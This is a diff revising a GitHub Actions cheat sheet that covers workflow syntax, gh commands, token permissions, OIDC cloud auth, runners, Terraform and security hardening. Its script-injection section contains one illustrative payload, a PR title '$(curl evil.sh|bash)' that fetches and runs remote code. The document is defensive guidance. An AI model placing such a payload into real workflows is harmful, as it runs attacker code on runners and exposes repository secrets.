@@ -1,13 +1,15 @@
 ---
 title: GitHub Actions Cheatsheet
-description: GitHub Actions platform engineering reference - workflow syntax, events, expressions, secrets, GITHUB_TOKEN permissions, OIDC cloud auth, reusable workflows, runners, containers, caching, environments, security hardening, and anti-patterns.
+description: "GitHub Actions: workflow YAML, gh commands, token permissions, OIDC to Azure and AWS, reusable workflows, runners, security settings and Terraform."
 ---
 
 # GitHub Actions Cheat Sheet
 
-GitHub Actions reference for platform and DevOps engineers. Covers workflow YAML, events and triggers, expressions and contexts, secrets and `GITHUB_TOKEN` permissions, OIDC cloud auth, reusable workflows and composite actions, runner and container options, environments, and the supply-chain hardening that production workflows need.
+Workflow YAML and `gh` commands to copy, plus the settings that stop a workflow leaking its token or running a stranger's code.
 
-> **Versions:** Workflow schema and runner images as of December 2026 (`actions/checkout@v7`, `actions/setup-node@v7`, `actions/cache@v6`, `actions/upload-artifact@v7`, `azure/login@v3`). Node 20 was removed from GitHub-hosted runners in September 2026 and JavaScript actions now run on Node 24 - move workflows still on older majors (`@v4` and earlier) to these releases, and keep self-hosted runners on v2.327.1 or later. Workflows live in `.github/workflows/*.yml`. Examples assume a Linux runner unless noted. Security guidance reflects current GitHub recommendations - **pin third-party actions to a full commit SHA** and **default `GITHUB_TOKEN` to read-only**.
+> **Versions:** Workflow schema and runner images as of December 2026 (`actions/checkout@v7`, `actions/setup-node@v7`, `actions/cache@v6`, `actions/upload-artifact@v7`, `azure/login@v3`). Examples assume a Linux runner unless noted.
+>
+> **Node 20 is gone:** it was removed from the Actions runners in September 2026, and JavaScript actions now run on Node 24. Move any workflow still on a Node 20 major (`checkout`, `setup-node` and `cache` v4, `upload-artifact` v5, `azure/login` v2, or anything earlier) to the releases above.
 >
 > **Last reviewed:** December 2026
 
@@ -15,7 +17,7 @@ GitHub Actions reference for platform and DevOps engineers. Covers workflow YAML
 
 ## GitHub CLI (`gh`)
 
-The `gh` CLI drives Actions from the terminal and from scripts - dispatch runs, tail logs, and manage secrets/variables without the web UI.
+Start runs, follow them, read the logs and manage secrets and variables without the web UI.
 
 ### Install and authenticate
 
@@ -27,8 +29,8 @@ winget install GitHub.cli                # Windows (or: scoop install gh)
 gh auth login                            # interactive: browser or token
 gh auth status                           # authenticated account + token scopes
 
-# CI / non-interactive: read a token from the environment
-export GH_TOKEN="$GITHUB_TOKEN"          # the workflow token, or a fine-grained PAT
+# CI / non-interactive: gh reads the token from GH_TOKEN
+export GH_TOKEN="<fine-grained PAT>"     # inside a workflow, set it in env: (see below)
 ```
 
 ### Drive workflows and runs
@@ -39,7 +41,7 @@ gh workflow run ci.yml -f environment=dev  # dispatch a workflow_dispatch run wi
 gh workflow disable ci.yml               # or: enable
 
 gh run list --workflow ci.yml -L 10      # recent runs
-gh run watch                             # live-tail the latest run
+gh run watch <run-id> --exit-status      # follow until done, fail if the run fails (no fine-grained PATs)
 gh run view <run-id> --log               # full logs (--log-failed for just failures)
 gh run rerun <run-id> --failed           # re-run only the failed jobs
 gh run download <run-id> -n dist         # pull a named artifact
@@ -55,7 +57,7 @@ gh variable set REGION --body uksouth
 gh cache list                             # or: gh cache delete <key>
 ```
 
-> ✅ Inside a workflow `gh` is preinstalled and authenticates from `GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}` - no login step. From a developer machine or external CI, scope a PAT to the minimum (fine-grained, single repo).
+Inside a workflow `gh` is preinstalled and there is no login step: set `GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}`. On your own machine or in another CI system, use a fine-grained PAT for a single repo with the minimum permissions.
 
 ---
 
@@ -63,7 +65,7 @@ gh cache list                             # or: gh cache delete <key>
 
 ### Workflow anatomy
 
-A workflow is `on` (events) + `jobs`, each job is `runs-on` (runner) + `steps`. Files are auto-discovered in `.github/workflows/`.
+A workflow has `on` (the events) and `jobs`. Each job has `runs-on` (the runner) and `steps`. GitHub picks up the `.yml` and `.yaml` files in `.github/workflows/`.
 
 ```yaml
 name: CI
@@ -114,14 +116,20 @@ on:
         options: [ dev, staging, prod ]
         default: dev
   schedule:
-    - cron: '0 2 * * *'                # UTC
+    - cron: '0 2 * * *'                # UTC unless timezone is set
+      timezone: 'Europe/London'        # optional, IANA name
   workflow_call: {}                    # makes this a reusable workflow
   workflow_run:                        # chain off another workflow
     workflows: [ "CI" ]
     types: [ completed ]
 ```
 
-> ⚠️ **`pull_request` vs `pull_request_target`**: `pull_request` runs in the **fork's** context with a **read-only** token and **no secrets** - safe for untrusted PRs. `pull_request_target` runs in the **base** repo context **with secrets** - do **not** check out and execute PR head code under it (see Security Hardening).
+`pull_request` runs on the PR's merge commit. What it can reach depends on where the PR came from:
+
+- **A fork:** a read-only token and no secrets, so it is safe for untrusted PRs. A private repository can be set to send write tokens and secrets.
+- **A branch in the same repository:** the secrets, and whatever `permissions:` grants. A PR opened by Dependabot is treated like a fork's.
+
+> ⚠️ `pull_request_target` gives the workflow your secrets even when the PR is from a fork. Do not check out and run the PR's code under it: see [the rules for it](#pull_request_target).
 
 ---
 
@@ -202,23 +210,21 @@ jobs:
     env:
       JOB_FLAG: 'x'                     # job-level env
     steps:
+      - uses: actions/checkout@v7
       - run: ./deploy.sh
         env:
           API_KEY: ${{ secrets.API_KEY }}     # repo/org/environment secret
           REGION:  ${{ vars.REGION }}         # non-sensitive config variable
 ```
 
-- **Secrets** (`secrets.*`) - encrypted, masked in logs, set at repo / org / **environment** scope. Environment secrets can be gated by protection rules.
-- **Variables** (`vars.*`) - non-sensitive config, same scopes, visible in logs.
-- **`GITHUB_TOKEN`** - auto-provisioned per run; covered next.
-
-> ⚠️ Secrets are **not** passed to workflows triggered by `pull_request` from forks. Don't design CI that requires secrets to validate untrusted PRs.
+- **Secrets** (`secrets.*`) are encrypted and masked in logs. Set them on the repo, the org or an **environment**. Production secrets go on an environment with [required reviewers](#environments--deployment-protection), not on the whole repo.
+- **Variables** (`vars.*`) are for non-sensitive config. They have the same scopes and are visible in logs.
 
 ---
 
 ## Permissions (`GITHUB_TOKEN`) ✅
 
-The `GITHUB_TOKEN` is minted per run. Set the **default to read-only** org/repo-wide, then grant the minimum each workflow needs.
+Each job gets its own `GITHUB_TOKEN`, which expires when the job ends. With no `permissions:` block it gets the repository or organisation default, so put the block in every workflow and grant the minimum. If a step is compromised, an over-broad token is a privilege-escalation path.
 
 ```yaml
 # Top-level: applies to all jobs unless overridden
@@ -236,15 +242,13 @@ jobs:
       - uses: actions/checkout@v7
 ```
 
-> ✅ Set **Settings → Actions → General → Workflow permissions → Read repository contents permission** (read-only default), and require approval for first-time contributors.
-> ✅ Declare `permissions:` explicitly in every workflow - an empty/over-broad token is a privilege-escalation path if a step is compromised.
-> ⚠️ `permissions: write-all` or relying on the legacy permissive default - avoid.
+`permissions: {}` gives the token nothing. Avoid `permissions: write-all`, and don't rely on the legacy permissive default: under **Settings → Actions → General → Workflow permissions**, set the org or repo to the read-only option (`contents` and `packages`). Require approval for first-time contributors as well.
 
 ---
 
 ## OIDC Cloud Authentication ✅
 
-No long-lived cloud secrets. The runner requests a short-lived OIDC token the cloud trusts via a federated credential.
+A stored cloud secret expires, and it can leak. With OIDC you don't store one: the runner requests a short-lived token, and the cloud trusts it through a federated credential.
 
 ```yaml
 # Azure (Workload Identity Federation)
@@ -255,7 +259,7 @@ jobs:
       id-token: write                   # mandatory for OIDC
       contents: read
     steps:
-      - uses: azure/login@v3
+      - uses: azure/login@dd104cccd42cbd608de2c6d3d0c5822097a29b4e  # v3.1.1
         with:
           client-id:       ${{ secrets.AZURE_CLIENT_ID }}
           tenant-id:       ${{ secrets.AZURE_TENANT_ID }}
@@ -265,13 +269,15 @@ jobs:
 
 ```yaml
 # AWS (IAM OIDC role assumption)
-      - uses: aws-actions/configure-aws-credentials@v6
+      - uses: aws-actions/configure-aws-credentials@789683517d297d8e6dae7a179e3ab5483a61a739  # v6.3.3
         with:
           role-to-assume: arn:aws:iam::123456789012:role/gha-deploy
           aws-region: eu-west-2
 ```
 
-> ✅ Scope the cloud-side federated credential to **specific repo + branch/environment** (e.g. `repo:org/app:ref:refs/heads/main` or `:environment:prod`). A wildcard subject lets any branch/PR assume the role.
+Scope the federated credential to a specific repo and a branch or environment (e.g. `repo:org/app:ref:refs/heads/main` or `:environment:prod`). A wildcard subject lets any branch or PR assume the role.
+
+> ⚠️ Repositories created, renamed or transferred on github.com after 15 July 2026 use the [immutable subject format](https://docs.github.com/en/actions/reference/security/oidc#immutable-subject-claims), which adds the owner and repository IDs: `repo:org@123456/app@456789:ref:refs/heads/main`. A credential in the old format does not match them. Older repositories keep the old format unless you opt in.
 
 ---
 
@@ -291,23 +297,32 @@ jobs:
   deploy:
     runs-on: ubuntu-latest
     steps:
-      - run: ./deploy.sh --env ${{ inputs.environment }}
+      - uses: actions/checkout@v7
+      - run: ./deploy.sh --env "$TARGET_ENV"
+        env:
+          TARGET_ENV: ${{ inputs.environment }}
+          DEPLOY_TOKEN: ${{ secrets.token }}
 ```
 
 ```yaml
 # caller
 jobs:
   call-deploy:
-    uses: org/repo/.github/workflows/reusable-deploy.yml@v1   # pin to tag/SHA
+    uses: org/repo/.github/workflows/reusable-deploy.yml@v1   # pin a SHA; a tag only for your own repos
     with:  { environment: prod }
     secrets: { token: "${{ secrets.DEPLOY_TOKEN }}" }
     # or: secrets: inherit
 ```
 
+`secrets: inherit` hands the called workflow every secret the caller can read. It [works only inside one organisation or enterprise](https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idsecretsinherit), so the risk is a shared workflow that another team can change. Pass the secrets it needs by name.
+
 ### Composite action
 
 ```yaml
 # .github/actions/setup/action.yml
+# after actions/checkout, call it with: uses: ./.github/actions/setup
+name: Setup
+description: Install Node and the npm dependencies
 runs:
   using: composite
   steps:
@@ -325,8 +340,8 @@ runs:
 |:--|:--|:--|
 | GitHub-hosted (`ubuntu-latest`, etc.) | Standard CI, no private network | Job time limits, public egress, cold tooling |
 | Larger hosted runners | Heavy builds (more CPU/RAM, GPU) | Cost per minute; configured at org level |
-| Self-hosted | Private network, special hardware, big caches | You secure/patch them; **never on public repos** |
-| Runner groups | Restrict which repos/workflows use a runner set | Manage membership deliberately |
+| Self-hosted | Private network, special hardware, big caches | You secure and patch them |
+| Runner groups | Restrict which repos/workflows use a runner set | You manage the membership |
 
 ```yaml
 jobs:
@@ -334,7 +349,9 @@ jobs:
     runs-on: [ self-hosted, linux, x64 ]   # match by labels
 ```
 
-> ⚠️ **Never attach self-hosted runners to public repositories.** A fork PR can run arbitrary code on them. Use ephemeral, autoscaled runners (e.g. Actions Runner Controller) and rebuild between jobs.
+> ⚠️ **Never attach self-hosted runners to public repositories.** A fork PR can run arbitrary code on them.
+
+Use ephemeral, autoscaled runners (e.g. Actions Runner Controller) and rebuild between jobs. Keep the runner software up to date: on github.com a runner below v2.329.0 can no longer register, and one with automatic updates off [gets no more jobs](https://docs.github.com/en/actions/reference/runners/self-hosted-runners) if it is not updated within 63 days of a new version.
 
 ---
 
@@ -345,7 +362,7 @@ jobs:
   test:
     runs-on: ubuntu-latest
     container:
-      image: node:22-bookworm            # whole job runs inside this image
+      image: node:26-bookworm            # whole job runs inside this image
     services:
       postgres:
         image: postgres:16
@@ -355,11 +372,13 @@ jobs:
           --health-cmd pg_isready --health-interval 10s
           --health-timeout 5s --health-retries 5
     steps:
+      - uses: actions/checkout@v7
+      - run: npm ci
       - run: npm test
         env: { DATABASE_URL: 'postgres://postgres:test@postgres:5432/postgres' }
 ```
 
-> ✅ Pin container images by digest (`image: node@sha256:...`) in production workflows for reproducibility.
+In production workflows pin the image by digest (`image: node@sha256:...`), so every run gets the same one.
 
 ---
 
@@ -384,7 +403,7 @@ concurrency:
   cancel-in-progress: true
 ```
 
-> ⚠️ Don't put a `cancel-in-progress` concurrency group on a **deploy** workflow - it can kill an in-flight production deploy. Use it for CI, not delivery.
+> ⚠️ Use `cancel-in-progress` for CI only. On a **deploy** workflow it can kill a production deploy that is half way through.
 
 ---
 
@@ -398,16 +417,27 @@ jobs:
       name: production                  # gated by environment protection rules
       url: https://app.example.com
     steps:
+      - uses: actions/checkout@v7
       - run: ./deploy.sh
 ```
 
-On the **Environment** (Settings → Environments): **required reviewers**, **wait timer**, **deployment branch policy** (only `main`/tags), and **environment secrets**. These apply regardless of which workflow targets the environment.
+The rules live under **Settings → Environments** and apply to every workflow that targets the environment:
+
+- **Required reviewers** and a **wait timer**. On a private repository both [need GitHub Enterprise](https://docs.github.com/en/actions/reference/workflows-and-actions/deployments-and-environments).
+- A **deployment branch policy**: only `main`, or tags.
+- **Environment secrets**.
+
+Administrators can bypass the rules unless you turn that off.
+
+Keep the deploy out of the CI workflow. When one workflow does build, test and deploy with no environment, nothing gates production.
 
 ---
 
 ## Security Hardening ✅
 
-> ✅ **Pin third-party actions to a full commit SHA**, not a tag - tags are mutable and a compromised tag is a supply-chain attack:
+### Pin actions to a commit SHA
+
+Pin third-party actions to a full commit SHA. Tags are mutable, and a compromised one is a supply-chain attack.
 
 ```yaml
 # good - immutable
@@ -416,7 +446,9 @@ On the **Environment** (Settings → Environments): **required reviewers**, **wa
 - uses: some-org/some-action@v1
 ```
 
-> ✅ **Avoid script injection.** Never interpolate untrusted input (`github.event.*.title/body/ref`, PR branch names) directly into a `run:` block - it executes as shell. Pass it through `env:` and reference the variable:
+### Script injection
+
+Never put untrusted input (`github.event.*.title/body/ref`, PR branch names) straight into a `run:` block: it executes as shell. Pass it through `env:` and use the variable.
 
 ```yaml
 # vulnerable: a PR titled  $(curl evil.sh|bash)  runs on the runner
@@ -426,20 +458,28 @@ On the **Environment** (Settings → Environments): **required reviewers**, **wa
   env: { TITLE: "${{ github.event.pull_request.title }}" }
 ```
 
-> ✅ **`pull_request_target` safely**: use it only for label/comment automation. Do **not** `checkout` the PR head ref and run its build/tests with secrets in scope - that hands fork code your token and secrets. Since July 2026 `actions/checkout` refuses to fetch fork PR code under `pull_request_target` (and `workflow_run` from a PR) unless you set `allow-unsafe-pr-checkout: true`, and public repositories get a default Actions event policy that blocks `pull_request_target` (enforced from 2 December 2026) unless you explicitly allow it.
-> ✅ Set least-privilege `permissions:`; default the token to read-only org-wide.
-> ✅ Restrict which actions can run (Settings → Actions → allow selected actions / verified creators).
-> ✅ Use **environment** secrets gated by reviewers for production, not repo-wide secrets.
+### `pull_request_target`
+
+It runs in the base repo's context, with your token and secrets. Use it only for label and comment automation. If you check out the PR head under it and run the build or tests, the fork's code gets both.
+
+GitHub blocks some of this:
+
+- `actions/checkout` v7, and the `@v2` to `@v6` tags since 20 July 2026, refuse to fetch fork PR code under `pull_request_target` (and `workflow_run` from a PR) unless you set `allow-unsafe-pr-checkout: true`. An older release pinned by SHA or exact version does not have the check, and neither does `git fetch` or `gh pr checkout` in a `run:` step.
+- Public repositories get a default Actions event policy that blocks `pull_request_target` unless you explicitly allow it (enforced from 2 December 2026).
+
+### Restrict which actions can run
+
+Under **Settings → Actions**, allow only selected actions or verified creators, and turn on **Require actions to be pinned to a full-length commit SHA**. That covers GitHub's own actions too.
+
+A [workflow lockfile](https://docs.github.com/en/actions/concepts/security/workflow-dependency-lockfiles) also satisfies it and keeps readable tags in the YAML: `gh extension install github/gh-actions-lock`, then `gh actions-lock`.
 
 ---
 
 ## Terraform
 
-Two distinct uses: **running** Terraform from a workflow, and **managing GitHub itself** with the `integrations/github` provider.
-
 ### Run Terraform with OIDC (no stored secret) ✅
 
-With `id-token: write`, the AzureRM provider picks up the GitHub Actions OIDC token automatically when `ARM_USE_OIDC=true` - no token-fetch step needed. Plan on PRs, apply only on `main`, gated by an environment.
+With `id-token: write` and `ARM_USE_OIDC=true` the AzureRM provider picks up the GitHub Actions OIDC token by itself, so there is no step to fetch one. This workflow plans on PRs and applies only on `main`, behind an environment.
 
 ```yaml
 name: terraform
@@ -456,29 +496,50 @@ permissions:
   contents: read
   pull-requests: write   # optional: comment the plan on the PR
 
+defaults:
+  run: { working-directory: infra }
+
+env:
+  ARM_USE_OIDC: "true"
+  ARM_TENANT_ID:       ${{ secrets.AZURE_TENANT_ID }}
+  ARM_SUBSCRIPTION_ID: ${{ secrets.AZURE_SUBSCRIPTION_ID }}
+
 jobs:
-  terraform:
+  plan:
     runs-on: ubuntu-latest
-    environment: ${{ github.ref == 'refs/heads/main' && 'production' || '' }}
-    defaults:
-      run: { working-directory: infra }
     env:
-      ARM_USE_OIDC: "true"
-      ARM_CLIENT_ID:       ${{ secrets.AZURE_CLIENT_ID }}
-      ARM_TENANT_ID:       ${{ secrets.AZURE_TENANT_ID }}
-      ARM_SUBSCRIPTION_ID: ${{ secrets.AZURE_SUBSCRIPTION_ID }}
+      ARM_CLIENT_ID: ${{ secrets.AZURE_CLIENT_ID }}   # repo secret: read-only identity
     steps:
       - uses: actions/checkout@v7
-      - uses: hashicorp/setup-terraform@v4
+      - uses: hashicorp/setup-terraform@dfe3c3f87815947d99a8997f908cb6525fc44e9e  # v4.0.1
         with: { terraform_version: 1.17.3 }
       - run: terraform init
       - run: terraform plan -out=tfplan
-      - name: Apply (main only)
-        if: github.ref == 'refs/heads/main' && github.event_name == 'push'
-        run: terraform apply -auto-approve tfplan
+      - uses: actions/upload-artifact@v7              # can hold secrets; anyone who can read the repo can get it
+        if: github.ref == 'refs/heads/main'
+        with: { name: tfplan, path: infra/tfplan, retention-days: 1 }
+
+  apply:
+    needs: plan
+    if: github.ref == 'refs/heads/main' && github.event_name == 'push'
+    runs-on: ubuntu-latest
+    environment: production                           # approve after reading the plan
+    env:
+      ARM_CLIENT_ID: ${{ secrets.AZURE_CLIENT_ID }}   # environment secret: deploy identity
+    steps:
+      - uses: actions/checkout@v7
+      - uses: hashicorp/setup-terraform@dfe3c3f87815947d99a8997f908cb6525fc44e9e  # v4.0.1
+        with: { terraform_version: 1.17.3 }
+      - uses: actions/download-artifact@v8
+        with: { name: tfplan, path: infra }
+      - run: terraform init
+      - run: terraform apply tfplan
 ```
 
-> ✅ Scope the Azure federated credential to the **environment** (`repo:org/app:environment:production`) so only the gated, reviewer-approved job can assume the deploy identity. PR runs have no environment, so their token subject is `repo:org/app:pull_request` - give PR plans a separate, read-only identity with its own federated credential (and its own `ARM_CLIENT_ID`) rather than widening the deploy one.
+Give the two jobs separate identities:
+
+- **Apply:** scope the federated credential to the environment (`repo:org/app:environment:production`, or [the form with IDs](#oidc-cloud-authentication-) for a newer repository), so only the job a reviewer approved can assume the deploy identity.
+- **Plan:** a read-only identity with its own `ARM_CLIENT_ID`. The job has no environment, so it needs two federated credentials: `repo:org/app:pull_request` for PRs and `repo:org/app:ref:refs/heads/main` for `main`. Don't widen the deploy identity to cover it.
 
 ### Manage GitHub with the `integrations/github` provider
 
@@ -487,7 +548,7 @@ terraform {
   required_providers {
     github = {
       source  = "integrations/github"
-      version = "~> 6.0"
+      version = "~> 6.12"
     }
   }
 }
@@ -505,8 +566,9 @@ resource "github_repository" "app" {
 
 # Supply-chain control: restrict which actions may run in this repo
 resource "github_actions_repository_permissions" "app" {
-  repository      = github_repository.app.name
-  allowed_actions = "selected"
+  repository           = github_repository.app.name
+  allowed_actions      = "selected"
+  sha_pinning_required = true # actions/* too
   allowed_actions_config {
     github_owned_allowed = true
     verified_allowed     = true
@@ -516,9 +578,9 @@ resource "github_actions_repository_permissions" "app" {
 
 # OIDC client id as an Actions secret, plus a non-sensitive variable
 resource "github_actions_secret" "azure_client_id" {
-  repository      = github_repository.app.name
-  secret_name     = "AZURE_CLIENT_ID"
-  plaintext_value = var.azure_client_id
+  repository  = github_repository.app.name
+  secret_name = "AZURE_CLIENT_ID"
+  value       = var.azure_client_id
 }
 
 resource "github_actions_variable" "region" {
@@ -528,50 +590,45 @@ resource "github_actions_variable" "region" {
 }
 
 # Production environment gated by a required reviewer + protected branches
+# (on a private repo, required reviewers need GitHub Enterprise)
 data "github_user" "lead" { username = "octocat" }
 
 resource "github_repository_environment" "prod" {
-  repository  = github_repository.app.name
-  environment = "production"
+  repository        = github_repository.app.name
+  environment       = "production"
+  can_admins_bypass = false
   reviewers { users = [data.github_user.lead.id] }
   deployment_branch_policy {
-    protected_branches     = true
+    protected_branches     = true # until a branch is protected, every branch can deploy
     custom_branch_policies = false
   }
 }
 ```
 
-> ✅ Manage repo secrets/variables and environment protection in Terraform so they're reviewed and auditable - but keep the GitHub-admin state in a separate, tightly-controlled repo.
+With secrets, variables and environment protection in Terraform, changes to them are reviewed and leave an audit trail. Keep the GitHub-admin state in a separate, tightly controlled repo.
 
 ---
 
 ## Anti-patterns
 
-- 🚨 **Unpinned third-party actions (`@v1` / `@main`)** - tags are mutable, so a compromised tag is a supply-chain attack. Pin third-party actions to a full commit SHA.
+What to look for when you review a workflow. The links have the reason and the fix.
 
-- 🚨 **Interpolating untrusted event data into `run:`** - the classic script-injection bug; `github.event.*.title/body/ref` executes as shell. Route it through `env:` and reference the variable.
-
-- 🚨 **`pull_request_target` + checkout of PR head + secrets** - this runs fork-controlled code in a context that has your token and secrets, i.e. remote code execution. Use it only for label/comment automation.
-
-- 🚨 **Self-hosted runners on public repos** - untrusted forks execute arbitrary code on your infrastructure. Use ephemeral, isolated runners and keep them off public repos.
-
-- ⚠️ **`permissions: write-all` or no `permissions:` block** - an over-broad `GITHUB_TOKEN` is a privilege-escalation path. Declare least privilege explicitly and default the token to read-only org-wide.
-
-- ⚠️ **Long-lived cloud secrets** - they expire and leak. Use OIDC federation with a subject scoped to a specific repo + branch/environment.
-
-- ⚠️ **`secrets: inherit` to third-party reusable workflows** - this hands over every secret in scope. Only inherit to workflows you own and control; pass explicit secrets otherwise.
-
-- ⚠️ **Designing CI that needs secrets to validate fork PRs** - forks don't receive secrets by design, so the gate silently can't run. Split untrusted validation from privileged steps.
-
-- ⚠️ **One mega-workflow doing build + test + deploy with no environment gates** - prod ends up ungated. Split delivery from CI and gate it with environment protection rules.
-
-- 🔬 **`cancel-in-progress` concurrency on deploy workflows** - it can abort a live production rollout mid-flight. Use it for CI, not delivery.
+- [Third-party actions on `@v1` or `@main`](#pin-actions-to-a-commit-sha)
+- [Event data straight into `run:`](#script-injection)
+- [`pull_request_target` with a checkout of the PR head](#pull_request_target)
+- [Self-hosted runners on public repos](#runners)
+- [`permissions: write-all`, or no `permissions:` block](#permissions-github_token-)
+- [Long-lived cloud secrets](#oidc-cloud-authentication-)
+- [`secrets: inherit` by default](#reusable-workflow-workflow_call)
+- [`cancel-in-progress` on a deploy](#caching-artifacts--concurrency)
+- [Build, test and deploy in one workflow with no gate](#environments--deployment-protection)
+- A check that needs secrets to validate fork PRs. Forks don't get secrets, so the gate can't run and nothing tells you. Split the checks on untrusted code from the steps that need privileges.
 
 ---
 
 ## References
 
-- [Workflow syntax for GitHub Actions](https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax) - authoritative key reference
+- [Workflow syntax for GitHub Actions](https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax) - every key
 - [Secure use reference for GitHub Actions](https://docs.github.com/en/actions/reference/security/secure-use) - injection, pinning, runners
 - [Automatic token authentication (`GITHUB_TOKEN`)](https://docs.github.com/en/actions/tutorials/authenticate-with-github_token) - permissions model
 - [OIDC hardening for cloud](https://docs.github.com/en/actions/concepts/security/openid-connect) - federated cloud auth
